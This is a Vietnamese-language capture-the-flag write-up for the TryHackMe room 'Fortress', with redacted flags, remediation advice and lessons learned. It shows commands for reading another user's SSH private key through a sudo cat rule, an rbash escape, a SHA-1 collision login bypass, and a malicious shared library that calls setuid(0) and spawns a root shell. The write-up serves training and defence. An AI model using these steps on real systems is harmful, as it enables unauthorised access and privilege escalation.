@@ -1,0 +1,152 @@
+---
+title: 'Fortress'
+description: 'Một backdoor Python decompile làm lộ creds hardcoded cho một dịch vụ tự chế; một trang PHP so sánh sha1() của hai input khác nhau bị đánh bại bằng một SHA-1 collision để làm lộ SSH key; một rbash escape và sudo cat chuyển user, và một SUID binary nạp shared library user ghi được bị hijack lên root.'
+date: 2026-03-01
+platform: tryhackme
+room: 'Fortress'
+roomUrl: 'https://tryhackme.com/room/fortress'
+difficulty: medium
+tags:
+  - 'ftp'
+  - 'web'
+  - 'reverse-engineering'
+  - 'crypto'
+  - 'hash-collision'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'hardcoded credentials'
+  - 'weak cryptographic hash'
+  - 'insecure sudo configuration'
+  - 'executable path hijacking'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Fortress" trên TryHackMe — một box nặng câu đố. Một backdoor Python decompile tiết lộ credential hardcoded cho một dịch vụ TCP tự chế, một trang PHP kiểm tra_ _`sha1($a)===sha1($b)`_ _với hai input khác nhau bị đánh bại bằng một SHA-1 collision để làm lộ một SSH key, một rbash escape và một_ _`sudo cat`_ _chuyển giữa các user, và một SUID binary nạp một shared library user ghi được bị hijack lên root._
+
+> Fortress là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Box này dùng flag dạng giá trị trần; flag, mật khẩu backdoor, và SSH key hiển thị dưới dạng `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+**FTP** nặc danh (5581) chứa một `.pyc` Python 2.7 → `uncompyle6` tiết lộ một backdoor trên cổng 5752 với **creds hardcoded** lưu dưới dạng số nguyên `bytes_to_long` → `long_to_bytes` khôi phục chúng (user `1337-h4x0r`) → dịch vụ trả về một path bí mật `t3mple_0f_y0ur_51n5` → fuzzing tìm `t3mple_0f_y0ur_51n5.php`, trang in ra một key nếu `sha1($user)===sha1($pass)` trong khi `$user != $pass` → giải bằng một **SHA-1 collision** (file SHAttered/SHA-mbles) để làm lộ **SSH key của h4rdy** → SSH đổ vào **rbash**, thoát qua `ssh -t "bash --noprofile"` + `PATH` → `sudo -u j4x0n /bin/cat` đọc user flag và **SSH key của j4x0n** → dưới j4x0n, một SUID `/opt/bt` nạp một **`/usr/lib/libfoo.so`** **user ghi được** → thay nó bằng một library `setuid(0);system("/bin/bash")` để lên **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>   # add 'fortress' and 'temple.fortress' to /etc/hosts
+```
+
+`nmap` cho thấy SSH, FTP nặc danh trên 5581, một dịch vụ tự chế trên 5752 (“Chapter 1: A Call for help”), và Apache trên 7331:
+
+```text
+22/tcp   open  ssh    OpenSSH 7.2p2 Ubuntu
+5581/tcp open  ftp    vsftpd 3.0.3   # anonymous
+5752/tcp open  ?      # custom: Username/Password prompt
+7331/tcp open  http   Apache 2.4.18
+```
+
+FTP nặc danh chứa `marked.txt` (cốt truyện) và `.file`, một file Python 2.7 đã biên dịch byte.
+
+### **Lỗ hổng**
+
+Fortress xếp chồng nhiều lỗi: credential hardcoded trong một binary decompile được, một **kiểm tra xác thực bị phá về mặt mật mã** (SHA-1 collision), một `sudo cat` cấu hình sai, và một SUID binary tin một library ghi được.
+
+<Callout type="insight">
+
+Tâm điểm là kiểm tra SHA-1: PHP cấp truy cập khi `sha1($test1) === sha1($test2)` **nhưng từ chối input bằng nhau** (`$test1 != $test2`). Điều đó chỉ có thể nếu hai input _khác nhau_ chia sẻ một SHA-1 hash — điều mà SHA-1 collision (SHAttered, và file chosen-prefix SHA-mbles ngắn) cung cấp. Ngay cả thông báo lỗi của trang cũng gào lên “COLLIDING”. Một hash dùng để kiểm tra bằng nhau chỉ an toàn bằng khả năng chống collision của nó; SHA-1 không còn.
+
+</Callout>
+
+### **Bước 1 — decompile backdoor → khôi phục creds dịch vụ**
+
+```text
+mv .file mycode.pyc && uncompyle6 -o . mycode.pyc
+# backdoor.py: usern/passw stored as bytes_to_long(...) integers, service on 5752
+```
+
+Đảo ngược encoding và nói chuyện với dịch vụ:
+
+```text
+python3 -c "from Crypto.Util.number import long_to_bytes; print(long_to_bytes(232340432076717036154994)); print(long_to_bytes(10555160959732308261529999676324629831532648692669445488))"
+# b'1337-h4x0r'   b'<redacted>'
+nc fortress 5752   # user 1337-h4x0r / pass <redacted> -> t3mple_0f_y0ur_51n5
+```
+
+### **Bước 2 — SHA-1 collision → làm lộ SSH key của h4rdy**
+
+Fuzzing với `t3mple_0f_y0ur_51n5` tìm trang `.php`. Source của nó so sánh `sha1($user)===sha1($pass)` với `$user != $pass` và giới hạn độ dài nhỏ. Gửi hai file SHA-1-colliding ngắn (cùng hash, khác byte) làm tham số GET `user`/`pass`:
+
+```text
+# two colliding blobs -> URL-encode each -> GET t3mple_0f_y0ur_51n5.php?user=<A>&pass=<B>
+# response -> m0td_f0r_j4x0n.txt -> contains h4rdy's OpenSSH private key
+```
+
+### **Bước 3 — thoát rbash, sudo cat → key của j4x0n (user flag)**
+
+```text
+ssh -i h4rdy_id_rsa h4rdy@fortress          # drops into rbash (restricted)
+ssh -i h4rdy_id_rsa h4rdy@fortress -t "bash --noprofile"
+export PATH=/bin:/usr/bin
+sudo -l   # (j4x0n) NOPASSWD: /bin/cat
+sudo -u j4x0n /bin/cat /home/j4x0n/user.txt          # <redacted>
+sudo -u j4x0n /bin/cat /home/j4x0n/.ssh/id_rsa       # -> j4x0n's SSH key
+ssh -i j4x0n_id_rsa j4x0n@fortress
+```
+
+### **Bước 4 — hijack shared library của một SUID binary → root**
+
+Dưới `j4x0n`, có một SUID binary `/opt/bt` (một “cái bẫy” in ra thông báo root giả). `strings` cho thấy nó nạp `libfoo.so`, và library đó nằm ở một đường dẫn **user ghi được** thuộc j4x0n:
+
+```text
+j4x0n@fortress:/opt$ find / -name libfoo.so -exec ls -al {} \; 2>/dev/null
+# -rwxrwxr-x 1 j4x0n j4x0n /usr/lib/libfoo.so
+```
+
+Thay nó bằng một library độc hại có hàm export sinh một root shell, rồi chạy SUID binary:
+
+```text
+// libfoo.c
+int foo(){ setgid(0); setuid(0); system("/bin/bash"); }
+```
+
+```text
+gcc -fPIC -shared -o libfoo.so libfoo.c
+cp libfoo.so /usr/lib/libfoo.so
+/opt/bt      # loads our libfoo.so as root
+root@fortress:~# cat /root/root.txt   # <redacted>
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.1** (`AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H`). Credential hardcoded trong một binary decompile được và một bypass xác thực bằng SHA-1 collision làm lộ một SSH key cho truy cập từ xa. Một `sudo cat` cấu hình sai đọc private key của user khác, và một SUID binary nạp một shared library user ghi được leo lên root đầy đủ — xâm phạm hoàn toàn host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không bao giờ hardcode credential** trong binary ship ra — decompile làm lộ chúng.
+- **Không xác thực bằng đẳng thức SHA-1.** Dùng một hash hiện đại và, cho auth, so sánh chính các bí mật (constant-time); SHA-1 collision khiến `sha1(a)===sha1(b)` vô nghĩa.
+- **Siết sudo.** `sudo -u user /bin/cat` đọc private key của user đó; không bao giờ cấp `cat` (hay bất kỳ lệnh đọc file nào) qua ranh giới tin cậy.
+- **Sửa việc nạp library của SUID.** Một SUID binary không được nạp library từ đường dẫn user quyền thấp ghi được; dùng đường dẫn tuyệt đối thuộc root và bảo vệ `RPATH`/secure-mode.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Decompile mọi thứ.** Một `.pyc` trao credential dịch vụ miễn phí.
+- **SHA-1 collide được.** Bất kỳ cổng `sha1(a)===sha1(b)` nào gục trước file SHAttered/SHA-mbles.
+- **`sudo cat`** **đọc bí mật, gồm SSH key.** Luật sudo đọc file vượt ranh giới đặc quyền.
+- **Library ghi được dưới SUID binary = root.** Kiểm tra cái một SUID binary nạp (`strings`, `ltrace`) và nơi library đó ghi được.
+
+Fortress là một box câu đố mà mỗi câu đố mã hoá một lỗ hổng thật — bí mật hardcoded, hashing hỏng, và một library hijack. Cảm ơn đã đọc.
